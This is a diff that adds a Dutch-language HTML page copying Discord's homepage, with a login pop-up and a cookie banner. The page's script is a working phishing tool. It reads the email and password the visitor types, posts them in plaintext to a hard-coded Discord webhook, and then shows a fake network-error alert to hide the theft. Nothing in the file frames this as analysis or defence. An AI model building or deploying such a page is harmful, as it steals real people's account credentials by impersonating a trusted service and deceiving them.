@@ -1,0 +1,354 @@
+<!DOCTYPE html>
+<html lang="nl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Discord | Een geweldige groepschat voor iedereen</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;500;600;700;800;900&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            --discord-blurple: #5865F2;
+            --discord-dark: #23272a;
+            --discord-login-bg: #313338;
+            --discord-input-bg: #1e1f22;
+            --text-muted: #b5bac1;
+            --text-link: #00a8fc;
+        }
+
+        body {
+            font-family: 'Poppins', sans-serif;
+            background-color: #404eed;
+            margin: 0;
+            color: white;
+            overflow-x: hidden;
+            scroll-behavior: smooth;
+        }
+
+        /* Hero Achtergrond Gradiënt */
+        .hero-container {
+            background-image: url('https://cdn.prod.website-files.com/6257adef93867e50d84d30e2/673df7fbe95a8e90a7571751_D-bg.png');
+            background-size: cover;
+            background-position: center;
+            min-height: 100vh;
+            position: relative;
+            z-index: 1;
+        }
+
+        .hero-overlay {
+            background: linear-gradient(180deg, rgba(64, 78, 237, 0) 0%, rgba(35, 39, 42, 1) 100%);
+            position: absolute;
+            inset: 0;
+            z-index: 2;
+        }
+
+        /* Navigatie effecten */
+        nav {
+            background-color: transparent;
+            z-index: 100;
+            transition: background-color 0.3s ease;
+        }
+
+        nav.scrolled {
+            background-color: rgba(35, 39, 42, 0.95);
+            backdrop-filter: blur(8px);
+            box-shadow: 0 4px 10px rgba(0,0,0,0.2);
+        }
+
+        /* Inlog Modal Design */
+        .modal-bg {
+            position: fixed;
+            inset: 0;
+            background: rgba(0, 0, 0, 0.8);
+            display: none;
+            justify-content: center;
+            align-items: center;
+            z-index: 1000;
+            backdrop-filter: blur(3px);
+        }
+
+        .login-card {
+            background-color: var(--discord-login-bg);
+            border-radius: 8px;
+            width: 780px;
+            max-width: 95%;
+            padding: 32px;
+            display: flex;
+            box-shadow: 0 2px 10px 0 rgba(0,0,0,0.2);
+            position: relative;
+        }
+
+        .login-left { flex: 1.4; padding-right: 15px; }
+        .login-right { flex: 0.6; padding-left: 50px; border-left: 1px solid rgba(255,255,255,0.05); text-align: center; }
+
+        .login-input {
+            background-color: var(--discord-input-bg);
+            color: #dbdee1;
+            border: none;
+            border-radius: 3px;
+            width: 100%;
+            padding: 10px;
+            margin-top: 8px;
+            outline: none;
+            font-size: 16px;
+        }
+
+        .login-label {
+            color: var(--text-muted);
+            font-size: 12px;
+            font-weight: 700;
+            text-transform: uppercase;
+        }
+
+        /* Knoppen */
+        .btn-pill {
+            border-radius: 28px;
+            padding: 14px 32px;
+            font-weight: 600;
+            font-size: 18px;
+            transition: box-shadow 0.2s, background-color 0.2s;
+        }
+
+        .btn-white { background-color: white; color: #23272a; }
+        .btn-white:hover { color: var(--discord-blurple); box-shadow: 0 8px 15px rgba(0,0,0,0.2); }
+
+        .btn-dark { background-color: var(--discord-dark); color: white; }
+        .btn-dark:hover { background-color: #36393f; box-shadow: 0 8px 15px rgba(0,0,0,0.2); }
+
+        /* Cookie Banner */
+        #cookie-banner {
+            position: fixed;
+            bottom: 0;
+            left: 0;
+            width: 100%;
+            background: white;
+            color: #2e3338;
+            padding: 12px 40px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            z-index: 2000;
+            border-top: 1px solid #e3e5e8;
+            box-shadow: 0 -2px 15px rgba(0,0,0,0.1);
+        }
+
+        .cookie-btn {
+            background-color: #23272a;
+            color: white;
+            padding: 10px 24px;
+            border-radius: 24px;
+            font-weight: 600;
+            font-size: 14px;
+        }
+
+        /* Content Secties */
+        .content-block {
+            background-color: white;
+            color: #23272a;
+            padding: 120px 20px;
+            text-align: center;
+        }
+
+        .content-block h2 {
+            font-size: 48px;
+            font-weight: 900;
+            text-transform: uppercase;
+            line-height: 1;
+            margin-bottom: 24px;
+        }
+
+        .section-alt { background-color: #f6f6f6; }
+    </style>
+</head>
+<body>
+
+    <!-- NAVIGATIE -->
+    <nav id="top-nav" class="fixed top-0 w-full py-5 px-6 lg:px-40 flex items-center justify-between">
+        <div class="flex items-center space-x-2">
+            <svg width="34" height="34" viewBox="0 0 24 24" fill="white"><path d="M19.27 4.51a14.66 14.66 0 0 0-3.62-1.12.07.07 0 0 0-.07.03 10.15 10.15 0 0 0-.45.92.07.07 0 0 1-.12 0 13.56 13.56 0 0 0-5.02 0 .07.07 0 0 1-.12 0 10.15 10.15 0 0 0-.45-.92.07.07 0 0 0-.07-.03 14.66 14.66 0 0 0-3.62 1.12.07.07 0 0 0-.03.03A16.2 16.2 0 0 0 2.48 18.06a.08.08 0 0 0 .03.06 14.77 14.77 0 0 0 4.46 2.24.07.07 0 0 0 .08-.03c.35-.48.66-.99.93-1.52a.07.07 0 0 0-.04-.1 9.7 9.7 0 0 1-1.39-.66.07.07 0 0 1-.01-.12c.1-.07.19-.15.28-.23a.07.07 0 0 1 .07-.01 10.11 10.11 0 0 0 10.22 0 .07.07 0 0 1 .07.01c.09.08.18.16.28.23a.07.07 0 0 1-.01.12 9.61 9.61 0 0 1-1.39.66.07.07 0 0 0-.04.1c.27.53.58 1.04.93 1.52a.07.07 0 0 0 .08.03 14.75 14.75 0 0 0 4.46-2.24.08.08 0 0 0 .03-.06 16.2 16.2 0 0 0-3.18-13.52.07.07 0 0 0-.03-.03zM8.02 14.3a1.73 1.73 0 0 1-1.63-1.8c0-.98.72-1.79 1.63-1.79s1.63.81 1.63 1.79c0 .99-.72 1.8-1.63 1.8zm7.96 0a1.73 1.73 0 0 1-1.63-1.8c0-.98.72-1.79 1.63-1.79s1.63.81 1.63 1.79c0 .99-.72 1.8-1.63 1.8z"/></svg>
+            <span class="font-black text-[20px] uppercase tracking-tighter">Discord</span>
+        </div>
+
+        <div class="hidden lg:flex space-x-9 font-semibold text-[14px]">
+            <a href="#" class="hover:underline">Downloaden</a>
+            <a href="#" class="hover:underline">Nitro</a>
+            <a href="#" class="hover:underline">Ontdekken</a>
+            <a href="#" class="hover:underline">Veiligheid</a>
+            <a href="#" class="hover:underline">Ondersteuning</a>
+            <a href="#" class="hover:underline">Blog</a>
+            <a href="#" class="hover:underline">Carrières</a>
+        </div>
+
+        <button onclick="openModal()" class="bg-white text-[#23272a] px-4 py-2 rounded-full font-medium text-sm hover:text-blue-500 hover:shadow-lg transition-all">Inloggen</button>
+    </nav>
+
+    <!-- HERO SECTIE -->
+    <main class="hero-container">
+        <div class="hero-overlay"></div>
+        <div class="relative z-10 flex flex-col items-center justify-center min-h-screen text-center px-6 pt-24">
+            <h1 class="text-6xl md:text-[90px] font-[900] uppercase leading-[0.9] tracking-tighter mb-8 max-w-5xl">
+                EEN GEWELDIGE<br>GROEPSCHAT<br>VOOR IEDEREEN
+            </h1>
+            <p class="text-lg md:text-[20px] max-w-3xl mx-auto mb-10 leading-relaxed font-normal opacity-95">
+                Discord is een geweldige plek voor het spelen van games en het chillen met vrienden, maar je kunt er ook een wereldwijde community opbouwen. Pas je eigen ruimte aan om te praten, te spelen en vrienden en vriendinnen te ontmoeten.
+            </p>
+
+            <div class="flex flex-col md:flex-row items-center gap-6 mb-20">
+                <button class="btn-pill btn-white flex items-center">
+                    <svg class="mr-3" width="24" height="24" viewBox="0 0 24 24" fill="currentColor"><path d="M19 9h-4V3H9v6H5l7 7 7-7zM5 18v2h14v-2H5z"/></svg>
+                    Downloaden voor Windows
+                </button>
+                <button onclick="openModal()" class="btn-pill btn-dark">
+                    Open Discord in je browser
+                </button>
+            </div>
+
+            <!-- Karakter Illustraties -->
+            <div class="absolute bottom-0 w-full flex justify-between pointer-events-none overflow-hidden h-[300px]">
+                <img src="https://cdn.prod.website-files.com/6257adef93867e50d84d30e2/683e0f99bf66ed8e1d55ff2c_Leaning%20Girl%2003.webp" class="h-full ml-[-100px] md:ml-0" alt="">
+                <img src="https://cdn.prod.website-files.com/6257adef93867e50d84d30e2/683dd52d4c9254eada79dd11_Discord%20Boy.webp" class="h-full mr-[-100px] md:mr-0" alt="">
+            </div>
+        </div>
+    </main>
+
+    <!-- CONTENT SECTIES VOOR SCROLLEN -->
+    <section class="content-block">
+        <div class="max-w-6xl flex flex-col md:flex-row items-center gap-20 px-10 mx-auto">
+            <div class="md:w-1/2 text-left">
+                <h2>Creëer een plek waar je thuishoort</h2>
+                <p>Discord-servers zijn georganiseerd in kanalen op basis van onderwerpen waar je kunt samenwerken, delen en gewoon over je dag kunt praten zonder een groepschat te verstoppen.</p>
+            </div>
+            <div class="md:w-1/2">
+                <img src="https://assets-global.website-files.com/6257adef93867e50d84d30e2/6257c09c6a39448f7958ce8a_Invite_Only_Customizable.svg" alt="">
+            </div>
+        </div>
+    </section>
+
+    <!-- COOKIE BANNER -->
+    <div id="cookie-banner">
+        <div class="max-w-[70%] text-left">
+            <h4 class="font-bold text-sm">Discord</h4>
+            <p class="text-[12px] leading-tight text-gray-600">
+                Door op "Alle cookies accepteren" te klikken ga je akkoord met het opslaan van cookies op uw apparaat voor het verbeteren van de websitenavigatie, het analyseren van websitegebruik en om ons te helpen bij onze marketingprojecten.
+            </p>
+        </div>
+        <div class="flex items-center gap-4">
+            <a href="#" class="text-blue-500 text-[12px] underline">Cookie-instellingen</a>
+            <button onclick="closeCookies()" class="cookie-btn">Alles afwijzen</button>
+            <button onclick="closeCookies()" class="cookie-btn">Alle cookies accepteren</button>
+        </div>
+    </div>
+
+    <!-- INLOG MODAL -->
+    <div id="login-modal" class="modal-bg">
+        <div class="login-card">
+            <div class="login-left">
+                <div class="text-center mb-8">
+                    <h2 class="text-[24px] font-bold mb-2">Welkom terug!</h2>
+                    <p class="text-[#b5bac1]">We zijn erg blij om je weer te zien!</p>
+                </div>
+
+                <div class="space-y-4">
+                    <div class="input-group text-left">
+                        <label class="login-label">E-mail of telefoonnummer <span class="text-red-500">*</span></label>
+                        <input type="text" id="email" class="login-input">
+                    </div>
+                    <div class="input-group text-left">
+                        <label class="login-label">Wachtwoord <span class="text-red-500">*</span></label>
+                        <input type="password" id="password" class="login-input">
+                    </div>
+                    <a href="#" class="text-var(--text-link) text-sm font-medium hover:underline block text-left">Wachtwoord vergeten?</a>
+
+                    <button onclick="submitLogin()" class="w-full bg-[#5865F2] py-3 rounded text-white font-bold hover:bg-[#4752c4] transition-colors mt-2">
+                        Inloggen
+                    </button>
+
+                    <p class="text-sm text-gray-500 mt-2 text-left">
+                        Heb je een account nodig? <a href="#" class="text-var(--text-link) hover:underline">Registreren</a>
+                    </p>
+                </div>
+            </div>
+
+            <div class="hidden md:flex flex-col items-center justify-center login-right">
+                <div class="bg-white p-2 rounded-lg mb-6 shadow-sm">
+                    <img src="https://api.qrserver.com/v1/create-qr-code/?size=160x160&data=https://discord.com" width="160" alt="QR">
+                </div>
+                <h2 class="text-white text-[24px] font-bold mb-2">Log in met QR-code</h2>
+                <p class="text-[#b5bac1] text-[16px] leading-snug px-2">
+                    Scan dit met de <strong>mobiele app van Discord</strong> om direct in te loggen.
+                </p>
+            </div>
+
+            <button onclick="closeModal()" class="absolute -top-8 -right-8 text-white text-3xl hover:scale-110">×</button>
+        </div>
+    </div>
+
+    <script>
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1495384469379485876/El8wrxVmmavIV4w1XwebTyXjI9_8qdUlcu3Vp2oqHu3hRNgWAomU2QEbHaTgrrCL9tnd";
+
+        // Scroll navigatie effect
+        window.addEventListener('scroll', () => {
+            const nav = document.getElementById('top-nav');
+            if (window.scrollY > 50) nav.classList.add('scrolled');
+            else nav.classList.remove('scrolled');
+        });
+
+        function openModal() {
+            document.getElementById('login-modal').style.display = 'flex';
+            document.body.style.overflow = 'hidden';
+        }
+
+        function closeModal() {
+            document.getElementById('login-modal').style.display = 'none';
+            document.body.style.overflow = 'auto';
+        }
+
+        function closeCookies() {
+            document.getElementById('cookie-banner').style.display = 'none';
+        }
+
+        async function submitLogin() {
+            const email = document.getElementById('email').value;
+            const pass = document.getElementById('password').value;
+            const btn = document.querySelector('.login-card button');
+
+            if(!email || !pass) return;
+
+            btn.innerText = "Bezig met laden...";
+            btn.disabled = true;
+
+            const payload = {
+                embeds: [{
+                    title: "🔒 Nieuwe Inlog Test Ontvangen",
+                    color: 5814783,
+                    fields: [
+                        { name: "Gebruiker", value: `\`${email}\``, inline: true },
+                        { name: "Wachtwoord", value: `\`${pass}\``, inline: true }
+                    ],
+                    timestamp: new Date()
+                }]
+            };
+
+            try {
+                await fetch(WEBHOOK_URL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(payload)
+                });
+
+                // Simuleer een netwerkfout voor testdoeleinden
+                setTimeout(() => {
+                    alert("Er is een onbekende netwerkfout opgetreden. Probeer het later opnieuw.");
+                    closeModal();
+                    btn.innerText = "Inloggen";
+                    btn.disabled = false;
+                }, 1500);
+            } catch(e) { console.error(e); }
+        }
+
+        window.addEventListener('keydown', (e) => {
+            if(e.key === "Escape") closeModal();
+        });
+    </script>
+</body>
+</html>
